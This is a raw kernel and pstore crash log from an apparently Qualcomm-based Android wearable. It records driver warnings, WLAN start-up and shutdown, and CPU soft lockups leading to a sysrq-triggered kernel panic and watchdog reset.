+[-] PS| [   25.239395][ T1289] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: mux DMIC2_MUX has no paths
+[-] PS| [   25.239438][ T1289] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: mux DMIC3_MUX has no paths
+[-] PS| [   25.240010][ T1289] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: mux I2S0_D1_L_MUX has no paths
+[-] PS| [   25.240216][ T1289] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: mux CDC_RX0_I2S1_D1_MUX has no paths
+[-] PS| [   25.240457][ T1289] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: unknown pin TX_WDMA0_CAP Capture
+[-] PS| [   25.240471][ T1289] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: unknown pin TX_WDMA1_CAP Capture
+[-] PS| [   25.240482][ T1289] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: unknown pin RX_WDMA2_CAP Capture
+[-] PS| [   25.240493][ T1289] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: unknown pin TX_RDMA0_PB Playback
+[-] PS| [   25.240503][ T1289] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: unknown pin RX_RDMA1_PB Playback
+[-] PS| [   25.240631][ T1289] msm_register_pm_qos_latency_controls: could not find component for lpass-cdc
+[-] PS| [   25.240660][ T1289] msm_register_pm_qos_latency_controls: could not find component for lpass-cdc
+[-] PS| [   25.240687][ T1289] msm_register_pm_qos_latency_controls: could not find component for lpass-cdc
+[-] PS| [   25.240703][ T1289] msm_register_pm_qos_latency_controls: could not find component for lpass-cdc
+[-] PS| [   25.240735][ T1289] msm_register_pm_qos_latency_controls: could not find component for lpass-cdc
+[-] PS| [   25.240780][ T1289] msm_register_pm_qos_latency_controls: could not find component for lpass-cdc
+[-] PS| [   25.283784][  T909] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   25.884983][  T909] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   26.049626][   T87] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   26.067598][  T340] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   26.067910][  T340] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| [   26.067939][  T340] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| [   26.080297][  T340] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   26.080604][  T340] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| [   26.080617][  T340] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| [   26.486451][  T909] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   27.137554][  T340] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   27.687866][  T480] tag mismatch entry->tag:1 tag:2
+[-] PS| [   27.729557][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4082] Screen on took ,pannel power on,allow_tn_enable_flag=0,last=255 now=2
+[-] PS| [   27.729627][ T1289] bt541_ts_device 1-0020: bt541_ts_resume start 
+[-] PS| [   27.729642][ T1289] bt541_ts_device 1-0020: bt541_ts_resume: already enabled
+[-] PS| [   28.193571][    T6] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   28.231937][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 534 (/system/bin/servicemanager)
+[-] PS| [   29.233015][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 534 (/system/bin/servicemanager)
+[-] PS| [   29.249602][  T381] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   29.493252][  T909] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   29.626428][    T1] init: Control message: Could not find 'android.hardware.sensors@2.1::ISensors/default' for ctl.interface_start from pid: 535 (/system/bin/hwservicemanager)
+[-] PS| [   29.627647][    T1] init: Control message: Could not find 'android.hardware.sensors@2.1::ISensors/default' for ctl.interface_start from pid: 535 (/system/bin/hwservicemanager)
+[-] PS| [   29.628029][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 534 (/system/bin/servicemanager)
+[-] PS| [   30.094644][  T909] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   30.234169][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 534 (/system/bin/servicemanager)
+[-] PS| [   30.305551][  T381] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   30.627321][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 534 (/system/bin/servicemanager)
+[-] PS| [   30.695708][  T909] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   31.116863][  T340] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   31.117247][  T340] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| [   31.117260][  T340] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| [   31.234981][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 534 (/system/bin/servicemanager)
+[-] PS| [   31.296656][  T909] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   31.329586][  T381] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   31.897569][  T909] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   33.236748][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 534 (/system/bin/servicemanager)
+[-] PS| [   33.535939][  T987] icnss2_qmi: Invalid Hang Data details, Offset:0x0, Length:0x0
+[-] PS| [   33.629403][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 534 (/system/bin/servicemanager)
+[-] PS| [   35.334466][   T66] wlan_pld:pld_get_user_msi_assignment:2241:: Not supported on type 1
+[-] PS| [   35.334489][   T66] [kworke][0x35a407ff2ea4][01:50:43.914648] qca_cld3_wlan: [66:E:TXRX] hif_print_hal_shadow_register_cfg: CONFIG_SHADOW_V2 not defined
+[-] PS| [   35.584003][   T66] [kworke][0x35a40848481d][01:50:44.164161] qca_cld3_wlan: [66:E:QDF] __cds_get_context: Module ID 66 context is Null (via hdd_update_ol_config)
+[-] PS| [   35.586997][   T66] [kworke][0x35a4084928a5][01:50:44.167154] qca_cld3_wlan: [66:E:QDF] __cds_get_context: Module ID 66 context is Null (via cds_open)
+[-] PS| [   35.588844][   T66] [kworke][0x35a40849b2e8][01:50:44.168998] qca_cld3_wlan: [66:F:WMA] WMA --> wmi_unified_attach - success
+[-] PS| [   35.602098][   T66] [kworke][0x35a4084d94ff][01:50:44.182253] qca_cld3_wlan: [66:E:QDF] htc_wait_target: Target Ready! TX resource : 2 size:2184, MaxMsgsPerHTCBundle = 1
+[-] PS| [   35.602134][   T66] [kworke][0x35a4084d97fc][01:50:44.182292] qca_cld3_wlan: [66:E:QDF] htc_setup_target_buffer_assignments: SVS Index : 1 TX : 0x100 : alloc:2
+[-] PS| [   35.605466][   T10] [kworke][0x35a4084e91cb][01:50:44.185623] qca_cld3_wlan: [10:E:QDF] Cannot malloc 0 bytes @ policy_mgr_init_dbs_hw_mode:1566
+[-] PS| [   35.605886][   T10] [kworke][0x35a4084eb14d][01:50:44.186043] qca_cld3_wlan: [10:E:WMA] wma_update_supported_bands: wrong supported band
+[-] PS| [   35.606024][   T10] [kworke][0x35a4084ebbb5][01:50:44.186182] qca_cld3_wlan: [10:E:TIF] get_sar_flag: failed to parse sar falg
+[-] PS| [   35.606050][   T10] [kworke][0x35a4084ebdb2][01:50:44.186209] qca_cld3_wlan: [10:E:TIF] init_deinit_populate_twt_cap_ext2: Extraction of twt capability failed
+[-] PS| [   35.606068][   T10] [kworke][0x35a4084ebf0b][01:50:44.186226] qca_cld3_wlan: [10:E:TIF] init_deinit_populate_dbs_or_sbs_cap_ext2: Extraction of twt capability failed
+[-] PS| [   35.606125][   T10] [kworke][0x35a4084ec354][01:50:44.186284] qca_cld3_wlan: [10:E:QDF] copy_fw_abi_version_tlv: copy_fw_abi_version_tlv: INIT_CMD version: 1, 0, 0x5f414351, 0x4c4d, 0x0, 0x0
+[-] PS| [   35.622177][   T10] [kworke][0x35a40853771a][01:50:44.202334] qca_cld3_wlan: [10:E:QDF] ready_extract_init_status_tlv: ready_extract_init_status_tlv:0
+[-] PS| [   35.629872][   T10] [kworke][0x35a40855b856][01:50:44.210030] qca_cld3_wlan: [10:E:HDD] __wlan_hdd_validate_mac_address: MAC is all zero (via hdd_update_tgt_cfg)
+[-] PS| [   35.644674][   T66] [kworke][0x35a4085a0e61][01:50:44.224831] qca_cld3_wlan: [66:E:WMI] send_action_oui_cmd_tlv: Invalid action id
+[-] PS| [   35.645198][   T66] [kworke][0x35a4085a35bc][01:50:44.225356] qca_cld3_wlan: [66:E:QDF] Cannot malloc 0 bytes @ hdd_init_channel_avoidance:12616
+[-] PS| [   39.875778][ T2247] bt_gpio_sw_ctrl not configured
+[-] PS| [   45.794916][   T10] [kworke][0x35a413f7c267][01:50:54.375071] qca_cld3_wlan: [10:E:WMI] wmi_unified_unregister_event_handler: event handler is not registered: evt id 0x1d01a
+[-] PS| [   45.795863][ T1700] [schedu][0x35a413f8095c][01:50:54.376018] qca_cld3_wlan: [1700:E:SYS] Processing SYS MC STOP
+[-] PS| [   48.167866][  T910] st21nfc_dev_read: i2c_master_recv returned -107
+[-] PS| [   67.697847][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=255 now=1
+[-] PS| [   67.911121][  T480] bt541_ts_device 1-0020: bt541_ts_suspend start!
+[-] PS| [   67.965527][  T480] bt541_ts_device 1-0020: bt541_ts_suspend end 
+[-] PS| [   68.108242][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=1 now=1
+[-] PS| [   68.108280][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4118] do not do bt541_ts_suspend
+[-] PS| [   68.401384][ T2991] st21nfc_dev_write : i2c_master_send returned -107
+[-] PS| [   96.151997][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4082] Screen on took ,pannel power on,allow_tn_enable_flag=1,last=1 now=2
+[-] PS| [   96.154759][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4095] do not do bt541_ts_resume
+[-] PS| [   96.434473][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4082] Screen on took ,pannel power on,allow_tn_enable_flag=1,last=2 now=2
+[-] PS| [   96.435685][  T262] bt541_ts_device 1-0020: bt541_ts_resume start 
+[-] PS| [   97.002450][  T566] bt541_ts_device 1-0020: bt541_touch_work: Failed to occupy work lock
+[-] PS| [   97.087253][ T2991] st21nfc_dev_write : i2c_master_send returned -107
+[-] PS| [   97.552306][  T262] bt541_ts_device 1-0020: bt541_ts_resume end info->work_state=0
+[-] PS| [  104.674186][    T0] msm_rpm_flush_requests: Error: more than 24 requests are buffered
+[-] PS| [  278.075377][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=2 now=1
+[-] PS| [  278.092125][  T480] bt541_ts_device 1-0020: bt541_ts_suspend start!
+[-] PS| [  278.146512][  T480] bt541_ts_device 1-0020: bt541_ts_suspend end 
+[-] PS| [  278.289322][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=1 now=1
+[-] PS| [  278.289358][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4118] do not do bt541_ts_suspend
+[-] PS| [  278.415227][ T2991] st21nfc_dev_write : i2c_master_send returned -107
+[-] PS| [  783.778543][  T363] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  783.875900][ T1002] [vndbin][0x35a760a26bc1][02:03:12.456050] qca_cld3_wlan: [1002:E:QDF] __cds_get_context: Module ID 61 context is Null (via wlan_hdd_pld_uevent)
+[-] PS| [  783.875986][ T1002] [vndbin][0x35a760a272bd][02:03:12.456142] qca_cld3_wlan: [1002:E:QDF] __cds_get_context: Module ID 61 context is Null (via hdd_pld_request_bus_bandwidth)
+[-] PS| [  783.876001][ T1002] [vndbin][0x35a760a273df][02:03:12.456157] qca_cld3_wlan: [1002:E:QDF] __cds_get_context: Module ID 71 context is Null (via hdd_pld_request_bus_bandwidth)
+[-] PS| [  783.891647][ T1002] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr before_shutdown event. response result: 1
+[-] PS| [  783.891689][ T1002] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [  783.943029][  T480] bt541_ts_device[zinitix_panel_notifier_cb: 4122] [touch]zinitix_panel_notifier_cb(DRM_PANEL_EVENT_FPS_CHANGE)+
+[-] PS| [  783.943443][  T480] tag mismatch entry->tag:1 tag:2
+[-] PS| [  784.337860][  T363] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  784.362170][  T607] cma: cma_alloc: qseecom_region: alloc failed, req-size: 11 pages, ret: -4
+[-] PS| [  784.375257][  T363] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  784.398105][  T355] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  784.398612][  T355] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  784.398816][  T355] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  784.398905][  T355] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  784.398992][  T355] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  784.399148][  T355] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  784.399230][  T355] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  784.399311][  T355] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  784.399387][  T355] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  784.399540][  T355] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  784.499997][  T262] [kworke][0x35a76159430d][02:03:13.080147] qca_cld3_wlan: [262:E:QDF] __cds_get_context: Module ID 61 context is Null (via wlan_hdd_pld_uevent)
+[-] PS| [  784.550628][ T1002] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr after_shutdown event. response result: 1
+[-] PS| [  784.550673][ T1002] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [  793.624880][    T1] libprocessgroup: Failed to kill process cgroup uid 0 pid 1310 in 219ms, 1 processes remain
+[-] PS| [  814.409107][    C0] rcu: INFO: rcu_preempt self-detected stall on CPU
+[-] PS| [  814.409151][    C0] rcu: 	0-....: (5249 ticks this GP) idle=1a1/1/0x4000000000000002 softirq=86042/86042 fqs=5179 last_accelerate: 0000/f65a dyntick_enabled: 0
+[-] PS| [  816.097711][   T19] rcu: INFO: rcu_preempt detected expedited stalls on CPUs/tasks: { 0-... } 5568 jiffies s: 1857 root: 0x1/.
+[-] PS| [  816.097760][   T19] rcu: blocking rcu_node structures (internal RCU debug):
+[-] PS| [  840.009106][    C0] watchdog: BUG: soft lockup - CPU#0 stuck for 45s! [libghostlock64.:29490]
+[-] PS| [  861.153139][    C0] BUG: workqueue lockup - pool cpus=0 node=0 flags=0x0 nice=0 stuck for 67s!
+[-] PS| [  877.421107][    C0] rcu: INFO: rcu_preempt self-detected stall on CPU
+[-] PS| [  877.421142][    C0] rcu: 	0-....: (21002 ticks this GP) idle=1a1/1/0x4000000000000002 softirq=86042/86042 fqs=20928 last_accelerate: 0000/33e3 dyntick_enabled: 0
+[-] PS| [  879.585177][   T19] rcu: INFO: rcu_preempt detected expedited stalls on CPUs/tasks: { 0-... } 21440 jiffies s: 1857 root: 0x1/.
+[-] PS| [  879.585224][   T19] rcu: blocking rcu_node structures (internal RCU debug):
+[-] PS| [  904.009106][    C0] watchdog: BUG: soft lockup - CPU#0 stuck for 104s! [libghostlock64.:29490]
+[-] PS| [  922.593139][    C0] BUG: workqueue lockup - pool cpus=0 node=0 flags=0x0 nice=0 stuck for 129s!
+[-] PS| [  940.433107][    C0] rcu: INFO: rcu_preempt self-detected stall on CPU
+[-] PS| [  940.433143][    C0] rcu: 	0-....: (36755 ticks this GP) idle=1a1/1/0x4000000000000002 softirq=86042/86042 fqs=36673 last_accelerate: 0000/716c dyntick_enabled: 0
+[-] PS| [  943.073172][   T19] rcu: INFO: rcu_preempt detected expedited stalls on CPUs/tasks: { 0-... } 37312 jiffies s: 1857 root: 0x1/.
+[-] PS| [  943.073215][   T19] rcu: blocking rcu_node structures (internal RCU debug):
+[-] PS| [  968.009105][    C0] watchdog: BUG: soft lockup - CPU#0 stuck for 164s! [libghostlock64.:29490]
+[-] PS| [  984.033140][    C0] BUG: workqueue lockup - pool cpus=0 node=0 flags=0x0 nice=0 stuck for 190s!
+[-] PS| [ 1003.445108][    C0] rcu: INFO: rcu_preempt self-detected stall on CPU
+[-] PS| [ 1003.445145][    C0] rcu: 	0-....: (52508 ticks this GP) idle=1a1/1/0x4000000000000002 softirq=86042/86042 fqs=52417 last_accelerate: 0000/aef5 dyntick_enabled: 0
+[-] PS| [ 1006.561172][   T19] rcu: INFO: rcu_preempt detected expedited stalls on CPUs/tasks: { 0-... } 53184 jiffies s: 1857 root: 0x1/.
+[-] PS| [ 1006.561201][   T19] rcu: blocking rcu_node structures (internal RCU debug):
+[-] PS| [ 1028.009107][    C0] watchdog: BUG: soft lockup - CPU#0 stuck for 220s! [libghostlock64.:29490]
+[-] PS| [ 1045.473138][    C0] BUG: workqueue lockup - pool cpus=0 node=0 flags=0x0 nice=0 stuck for 252s!
+[-] PS| [ 1066.457114][    C0] rcu: INFO: rcu_preempt self-detected stall on CPU
+[-] PS| [ 1066.457155][    C0] rcu: 	0-....: (68261 ticks this GP) idle=1a1/1/0x4000000000000002 softirq=86042/86042 fqs=68164 last_accelerate: 0000/ec7e dyntick_enabled: 0
+[-] PS| [ 1070.049159][   T19] rcu: INFO: rcu_preempt detected expedited stalls on CPUs/tasks: { 0-... } 69056 jiffies s: 1857 root: 0x1/.
+[-] PS| [ 1070.049200][   T19] rcu: blocking rcu_node structures (internal RCU debug):
+[-] PS| [ 1089.536959][T21466] init: Reboot thread timed out
+[-] PS| [ 1089.537237][T21466] init: Trigger crash at last!
+[-] PS| [ 1089.537443][T21466] sysrq: Trigger a crash
+[-] PS| [ 1089.537457][T21466] Kernel panic - not syncing: sysrq triggered crash
+[-] PS| [ 1089.537629][T21466] SMP: stopping secondary CPUs
+[-] PS| [ 1089.537643][    C0] VendorHooks: CPU0: stopping
+[-] PS| [ 1089.537914][    C1] VendorHooks: CPU1: stopping
+[-] PS| [ 1089.538125][    C3] VendorHooks: CPU3: stopping
+[-] PS| [ 1089.541616][T21466] Skip md ftrace buffer dump for: 0x1609e0
+[-] PS| [ 1089.541636][T21466] cpufreq_hw_debug: cpufreq_panic_callback: FREQUENCY DOMAIN 0
+[-] PS| [ 1089.541647][T21466] cpufreq_hw_debug: cpufreq_panic_callback:        PERF_STATE_DESIRED: 0x00000003
+[-] PS| [ 1089.541658][T21466] cpufreq_hw_debug: cpufreq_panic_callback:            CYCLE_CNTR_VAL: 0x165a9ea2
+[-] PS| [ 1089.541668][T21466] cpufreq_hw_debug: cpufreq_panic_callback:             PSTATE_STATUS: 0xc4598318
+[-] PS| [ 1089.541683][T21466] kgsl kgsl-3d0: snapshot: device is powered off
+[-] PS| [ 1089.741739][T21466] Kernel Offset: 0x1b6ec00000 from 0xffffffc008000000
+[-] PS| [ 1089.741748][T21466] PHYS_OFFSET: 0x40000000
+[-] PS| [ 1089.741754][T21466] CPU features: 0x0,00004001,20000846
+[-] PS| [ 1089.741763][T21466] Memory Limit: none
+[-] PS| [ 1089.778167][T21466] msm_watchdog f017000.qcom,wdt: Causing a QCOM Apps Watchdog bite!
+[-] PS| [ 1089.778188][T21466] msm_watchdog f017000.qcom,wdt: Wdog - STS: 0x3d5e, CTL: 0x3, BARK TIME: 0x47fe5, BITE TIME: 0x47fe5
+[-] pstore: /sys/fs/pstore/console-ramoops-0 tail done (400 of 558 lines)
+[-] pstore: /sys/fs/pstore/dmesg-ramoops-0 -> 65535 bytes, dumping tail
+[-] PS| <6>[   45.204832][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   45.207057][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   45.207077][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   45.207171][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <12>[   45.353067][  T909] healthd: battery l=100 v=4418 t=34.6 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   45.494490][  T909] healthd: battery l=100 v=4421 t=34.8 h=2 st=4 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <4>[   45.508057][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   45.508085][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   45.508092][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=56,payload_size=1
+[-] PS| <6>[   45.508100][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   45.511432][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   45.511455][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   45.511549][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <12>[   45.596919][  T909] healthd: battery l=100 v=4378 t=34.7 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   45.668139][  T909] healthd: battery l=100 v=4379 t=34.8 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   45.719249][  T909] healthd: battery l=100 v=4364 t=34.7 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <6>[   45.793313][  T988] [kworke][0x35a413f749f0][01:50:54.373466] qca_cld3_wlan: [988:I:HDD] hdd_psoc_idle_timeout_callback: Psoc idle timeout elapsed; starting psoc shutdown
+[-] PS| <3>[   45.794916][   T10] [kworke][0x35a413f7c267][01:50:54.375071] qca_cld3_wlan: [10:E:WMI] wmi_unified_unregister_event_handler: event handler is not registered: evt id 0x1d01a
+[-] PS| <3>[   45.795863][ T1700] [schedu][0x35a413f8095c][01:50:54.376018] qca_cld3_wlan: [1700:E:SYS] Processing SYS MC STOP
+[-] PS| <12>[   45.804278][  T909] healthd: battery l=100 v=4383 t=34.7 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <6>[   45.807589][   T10] [kworke][0x35a413fb78e8][01:50:54.387745] qca_cld3_wlan: [10:I:WMI] WMI Stop
+[-] PS| <6>[   45.807616][   T10] [kworke][0x35a413fb7b2a][01:50:54.387775] qca_cld3_wlan: [10:I:HTC] htc_stop: endpoints cleanup
+[-] PS| <6>[   45.807616][   T10] 
+[-] PS| <6>[   45.807636][   T10] [kworke][0x35a413fb7ca0][01:50:54.387794] qca_cld3_wlan: [10:I:HTC] htc_stop: stopping hif layer
+[-] PS| <6>[   45.807636][   T10] 
+[-] PS| <4>[   45.812288][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   45.812323][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   45.812332][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=60,payload_size=1
+[-] PS| <6>[   45.812341][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   45.818026][   T10] [kworke][0x35a413fe8764][01:50:54.398178] qca_cld3_wlan: [10:I:HTC] htc_stop: flush endpoints Tx lookup queue
+[-] PS| <6>[   45.818026][   T10] 
+[-] PS| <6>[   45.818056][   T10] [kworke][0x35a413fe8a28][01:50:54.398215] qca_cld3_wlan: [10:I:HTC] htc_stop: resetting endpoints state
+[-] PS| <6>[   45.818056][   T10] 
+[-] PS| <6>[   45.819252][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   45.819274][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   45.819407][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <6>[   45.825386][   T10] [kworke][0x35a41400af6d][01:50:54.405539] qca_cld3_wlan: [10:I:TXRX] Global total 3600 :: avail 3600 invalid flow_pool 0 
+[-] PS| <6>[   45.825414][   T10] [kworke][0x35a41400b200][01:50:54.405573] qca_cld3_wlan: [10:I:TXRX] maps 0 pool unmaps 0 pool resize 0 pkt drops 0
+[-] PS| <6>[   45.856149][   T10] [kworke][0x35a41409ad24][01:50:54.436229] qca_cld3_wlan: [10:I:HTT] max pool size 64 pool filled 0
+[-] PS| <6>[   45.856759][   T10] [kworke][0x35a41409e05f][01:50:54.436911] qca_cld3_wlan: [10:I:QDF] pktlogmod_exit: pkt_log module cleanup
+[-] PS| <6>[   45.856788][   T10] [kworke][0x35a41409e307][01:50:54.436946] qca_cld3_wlan: [10:I:QDF] pktlog_detach: detach pktlog resources
+[-] PS| <6>[   45.859190][   T10] [kworke][0x35a4140a96b1][01:50:54.439342] qca_cld3_wlan: [10:I:OSIF] os_if_spectral_free_skb: Socket buffer is null, msg_type= 0
+[-] PS| <6>[   45.859219][   T10] [kworke][0x35a4140a9955][01:50:54.439377] qca_cld3_wlan: [10:I:OSIF] os_if_spectral_free_skb: Socket buffer is null, msg_type= 1
+[-] PS| <6>[   45.859228][   T10] [kworke][0x35a4140a9a10][01:50:54.439387] qca_cld3_wlan: [10:I:OSIF] os_if_spectral_free_skb: Socket buffer is null, msg_type= 2
+[-] PS| <6>[   45.869393][   T10] [kworke][0x35a4140d93df][01:50:54.449545] qca_cld3_wlan: [10:I:HTC] htc_cleanup: Non flow ctrl enabled endpoints nbuf map: 4, unamp: 0
+[-] PS| <12>[   45.924015][  T909] healthd: battery l=100 v=4390 t=34.8 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <6>[   45.944757][   T10] [kworke][0x35a41423a885][01:50:54.524913] qca_cld3_wlan: [10:I:SPECTRAL] target_if_spectral_detach: spectral detach
+[-] PS| <6>[   45.944794][   T10] [kworke][0x35a41423ab77][01:50:54.524952] qca_cld3_wlan: [10:I:GREEN_AP] wlan_green_ap_pdev_obj_destroy_notification: Deleting green ap pdev obj, green ap ctx: 0000000000000000, pdev: 0000000000000000
+[-] PS| <6>[   45.944808][   T10] [kworke][0x35a41423ac8e][01:50:54.524967] qca_cld3_wlan: [10:I:GREEN_AP] wlan_green_ap_pdev_obj_destroy_notification: green ap deletion successful
+[-] PS| <6>[   46.023116][   T10] [kworke][0x35a4143a9d17][01:50:54.603268] qca_cld3_wlan: [10:I:HIF] hif_vote_link_down: Down_linkstate_vote 0
+[-] PS| <4>[   46.120036][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   46.120074][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   46.120082][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=61,payload_size=1
+[-] PS| <6>[   46.120091][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   46.127829][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   46.127856][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   46.127966][ T2061] slate_mobvoi_rpc_char_close
+[-] PS| <12>[   46.128754][  T909] healthd: battery l=100 v=4398 t=34.7 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <12>[   46.191685][  T909] healthd: battery l=100 v=4389 t=34.7 h=2 st=2 c=61945 fc=640000 cc=3 chg=u
+[-] PS| <4>[   46.430409][ T2061] slate_mobvoi_rpc_char_open
+[-] PS| <6>[   46.430442][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl cmd=0x80551001,arg=3776599300
+[-] PS| <6>[   46.430449][ T2061] slate_mobvoi_rpc:p_rpc_data: opcode=85,payload_size=1
+[-] PS| <6>[   46.430457][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup hold
+[-] PS| <6>[   46.461886][ T2061] slate_mobvoi_rpc:rpc tx msg,wakeup release
+[-] PS| <6>[   46.461906][ T2061] slate_mobvoi_rpc:slate_mobvoi_rpc_ioctl rs=0
+[-] PS| <4>[   46.461989][ T2061] slate_mobvoi_rpc_char_close
